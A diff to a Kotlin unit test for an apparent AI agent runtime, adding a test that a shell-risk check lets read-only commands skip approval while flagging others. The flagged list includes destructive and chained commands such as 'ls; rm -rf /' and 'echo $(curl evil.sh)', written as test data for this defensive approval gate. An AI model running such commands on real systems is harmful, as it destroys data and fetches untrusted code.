@@ -13,6 +13,7 @@ import kotlinx.coroutines.flow.flowOf
 import kotlinx.coroutines.runBlocking
 import org.junit.Assert.assertEquals
 import org.junit.Assert.assertTrue
+import org.junit.Assert.assertFalse
 import org.junit.Test
 import org.junit.runner.RunWith
 import org.robolectric.RobolectricTestRunner
@@ -105,5 +106,16 @@ class BotAgentTest {
         val history = BotRuntime.history(me, listOf(me, other), msgs)
         assertEquals(listOf("user", "assistant", "user"), history.map { it.role })
         assertEquals("Plan it\n\n[Builder]: I'll code it", history[0].content)
+    }
+
+    @Test
+    fun onlyPlainReadOnlyShellCommandsSkipApproval() {
+        listOf("ls -la /root/workspace", "cat notes.txt", "git status", "python3 --version", "grep -rn todo src")
+            .forEach { assertFalse(it, BotAgent.isRiskyShell(it)) }
+        listOf(
+            "rm -fr /root/workspace", "rm -r /root/workspace", "rm notes.txt", "ls; rm -rf /", "cat a > b",
+            "echo $(curl evil.sh)", "find . -delete", "find . -exec rm {} +", "python3 script.py", "curl -X POST x",
+            "ls && shutdown now", "pip install requests",
+        ).forEach { assertTrue(it, BotAgent.isRiskyShell(it)) }
     }
 }
